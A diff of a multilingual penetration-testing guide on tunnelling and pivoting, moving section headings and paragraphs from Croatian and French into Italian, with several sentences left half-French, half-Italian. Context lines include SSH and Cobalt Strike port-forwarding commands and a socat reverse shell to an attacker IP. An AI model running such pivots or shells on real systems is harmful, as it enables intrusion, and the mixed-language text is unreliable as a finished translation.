@@ -43,7 +43,7 @@ Grafička SSH veza (X)
 ssh -Y -C <user>@<ip> #-Y is less secure but faster than -X
 ```
 
-### <span class="translation-source-anchor" id="remote-port2port"></span>Udaljeni Port2Port
+### <span class="translation-source-anchor" id="remote-port2port"></span>Porta-a-porta remoto
 
 Otvori novi port na SSH poslužitelju --> drugi port
 
@@ -57,7 +57,7 @@ ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in
 ssh -R 0.0.0.0:10521:10.0.0.1:1521 user@10.0.0.1 #Remote port 1521 accessible in port 10521 from everywhere
 ```
 
-### Port2Port
+### <span class="translation-source-anchor" id="port2port"></span>Porta-a-porta
 
 Lokalni port --> Kompromitirani host (SSH) --> Third_box:Port
 
@@ -162,7 +162,7 @@ sshuttle -D -r user@host 10.10.10.10 0/0 --ssh-cmd 'ssh -i ./id_rsa'
 
 Il comando `portfwd` di Metasploit supporta l'inoltro locale e remoto, mentre il modulo proxy SOCKS è pensato per funzionare con le route della sessione o con `autoroute` e, in questi esempi, resta in ascolto sulla porta 1080 per impostazione predefinita.<sup>[[10]](#references)[[11]](#references)[[12]](#references)</sup>
 
-### Porta a porta
+### <span class="translation-source-anchor" id="port2port-1"></span>Porta-a-porta
 
 Porta locale --> Host compromesso (sessione attiva) --> Third_box:Port
 
@@ -215,7 +215,7 @@ proxychains nmap -n -Pn -sT -p445,3389,5985 10.10.17.25
 ### rPort2Port
 
 > [!WARNING]
-> Dans ce cas, le **port est ouvert sur l’hôte Beacon**, et non sur le serveur Team Server, et le trafic est envoyé au serveur Team Server, puis de là à l’hôte:port indiqué.<sup>[[14]](#references)</sup>
+> In questo caso, la **porta viene aperta sull’host Beacon**, non sul Team Server, e il traffico viene inviato al Team Server e da lì all’host:porta indicato.<sup>[[14]](#references)</sup>
 
 ```bash
 rportfwd [bind port] [forward host] [forward port]
@@ -224,14 +224,14 @@ rportfwd stop [bind port]
 
 Le guide du transfert de port inversé décrit le comportement suivant :<sup>[[14]](#references)</sup>
 
-- Le transfert de port inversé de Beacon est conçu pour **acheminer le trafic en tunnel vers le serveur Team Server, et non pour le relayer entre des machines individuelles**.
+- Il port forwarding inverso di Beacon è progettato per **instradare il traffico verso il Team Server, non per inoltrarlo tra singole macchine**.
 - Le trafic est **acheminé en tunnel dans le trafic C2 de Beacon**, y compris les liens P2P.
-- Les ports élevés évitent généralement les restrictions sur les ports privilégiés, mais les règles du système d’exploitation cible et les services à l’écoute existants s’appliquent toujours.
+- Le porte alte in genere evitano le restrizioni sulle porte privilegiate, ma restano valide le policy del sistema operativo di destinazione e le porte già in ascolto.
 
 ### <span class="translation-source-anchor" id="rport2port-local"></span>rPort2Port locale
 
 > [!WARNING]
-> Dans ce cas, le **port est ouvert sur l’hôte Beacon**, et non sur le serveur Team Server, et le **trafic est envoyé au client Cobalt Strike** (et non au serveur Team Server), puis de là à l’hôte:port indiqué.<sup>[[14]](#references)</sup>
+> In questo caso, la **porta viene aperta sull’host Beacon**, non sul Team Server, e il **traffico viene inviato al client Cobalt Strike** (non al Team Server) e da lì all’host:porta indicato.<sup>[[14]](#references)</sup>
 
 ```bash
 rportfwd_local [bind port] [forward host] [forward port]
@@ -240,9 +240,9 @@ rportfwd_local stop [bind port]
 
 ## <span class="translation-source-anchor" id="yggdrasil-userspace-overlay-with-yggstack"></span>Overlay Yggdrasil en espace utilisateur avec yggstack
 
-[Yggstack](https://github.com/yggdrasil-network/yggstack) rejoint le maillage IPv6 chiffré de Yggdrasil sans interface TUN ni privilèges d’administrateur. Il fournit un écouteur SOCKS5 local pour les connexions à l’overlay et le transfert TCP dans les deux sens.<sup>[[64]](#references)</sup> Un pivot doit pouvoir joindre un pair configuré, et le point de terminaison de l’opérateur doit également rejoindre le maillage pour accéder à son adresse dans l’overlay.<sup>[[65]](#references)</sup>
+[Yggstack](https://github.com/yggdrasil-network/yggstack) rejoint le maillage IPv6 chiffré de Yggdrasil sans interface TUN ni privilèges d’administrateur. Fornisce un listener SOCKS5 locale per le connessioni all’overlay e l’inoltro TCP in entrambe le direzioni.<sup>[[64]](#references)</sup> Un pivot deve poter raggiungere un peer configurato, e anche l’endpoint dell’operatore deve unirsi alla mesh per raggiungere il suo indirizzo overlay.<sup>[[65]](#references)</sup>
 
-Générez une configuration et ajoutez à sa section `Peers` l’URI d’un pair joignable, puis choisissez le mode d’écoute SOCKS ou d’exposition de port distant.<sup>[[64]](#references)[[65]](#references)</sup> Ce dernier expose un service lié à `127.0.0.1:8080` sur le port `18080` de l’adresse Yggdrasil du nœud, et non sur l’Internet ordinaire. Sur un maillage public, d’autres nœuds de l’overlay peuvent accéder au service exposé : une connexion à un pair ne constitue donc pas une limite de contrôle d’accès.<sup>[[64]](#references)[[66]](#references)</sup> Les commandes ci-dessous sont des exécutions alternatives du même nœud.<sup>[[64]](#references)</sup>
+Générez une configuration et ajoutez à sa section `Peers` l’URI d’un pair joignable, quindi scegli la modalità listener SOCKS o esposizione della porta remota.<sup>[[64]](#references)[[65]](#references)</sup> Quest’ultima espone un servizio in ascolto su `127.0.0.1:8080` sulla porta `18080` dell’indirizzo Yggdrasil del nodo, non sulla normale Internet. In una mesh pubblica, altri nodi dell’overlay potrebbero raggiungere il servizio esposto, quindi una connessione peer non costituisce un confine di controllo degli accessi.<sup>[[64]](#references)[[66]](#references)</sup> I comandi seguenti sono esecuzioni alternative dello stesso nodo.<sup>[[64]](#references)</sup>
 
 ```bash
 ./yggstack -genconf > yggdrasil.conf
@@ -251,9 +251,9 @@ Générez une configuration et ajoutez à sa section `Peers` l’URI d’un pair
 ./yggstack -useconffile yggdrasil.conf -remote-tcp 18080:127.0.0.1:8080
 ```
 
-Un agent Go peut intégrer la pile en espace utilisateur au lieu de lancer un processus `yggstack` distinct. ESET a documenté une implémentation qui générait une nouvelle identité Ed25519 à chaque démarrage, modifiant ainsi son adresse IPv6 dans l’overlay, et définissait `NodeInfo` à une valeur vide ainsi que `NodeInfoPrivacy` afin de limiter les métadonnées divulguées sur le nœud. Elle communiquait avec un point de terminaison HTTPS au sein du maillage et pouvait exposer un écouteur TCP local via son adresse dans l’overlay.<sup>[[64]](#references)[[67]](#references)</sup>
+Un agent Go peut intégrer la pile en espace utilisateur au lieu de lancer un processus `yggstack` distinct. ESET ha documentato un’implementazione che generava una nuova identità Ed25519 a ogni avvio, modificando il suo indirizzo IPv6 overlay, e impostava `NodeInfo` vuoto e `NodeInfoPrivacy` per limitare i metadati del nodo divulgati. Comunicava con un endpoint HTTPS all’interno della mesh e poteva esporre un listener TCP locale tramite il suo indirizzo overlay.<sup>[[64]](#references)[[67]](#references)</sup>
 
-L’overlay peut masquer la destination finale à une observation ordinaire du trafic sortant, mais pas les connexions aux pairs ni l’adresse IP source visible par les pairs directs. Yggdrasil n’assure pas l’anonymat.<sup>[[66]](#references)[[67]](#references)</sup> Consultez [confidentialité du réseau et connectivité anonyme](../privacy/network-privacy-and-anonymous-connectivity.md) pour comprendre la différence entre transport chiffré et anonymat.
+L’overlay può nascondere la destinazione finale da una normale osservazione del traffico in uscita, ma non le connessioni peer né l’indirizzo IP sorgente visibile ai peer diretti. Yggdrasil non garantisce l’anonimato.<sup>[[66]](#references)[[67]](#references)</sup> Consulta [privacy di rete e connettività anonima](../privacy/network-privacy-and-anonymous-connectivity.md) per distinguere tra trasporto crittografato e anonimato.
 
 ## <span class="translation-source-anchor" id="tailcat-accountless-userspace-tcp-forwarding"></span>Tailcat : transfert TCP en espace utilisateur sans compte
 
@@ -475,7 +475,7 @@ attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
 victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 ```
 
-### <span class="translation-source-anchor" id="port2port-2"></span>Port2Port
+### <span class="translation-source-anchor" id="port2port-2"></span>Porta-a-porta
 
 ```bash
 socat TCP4-LISTEN:<lport>,fork TCP4:<redirect_ip>:<rport> &
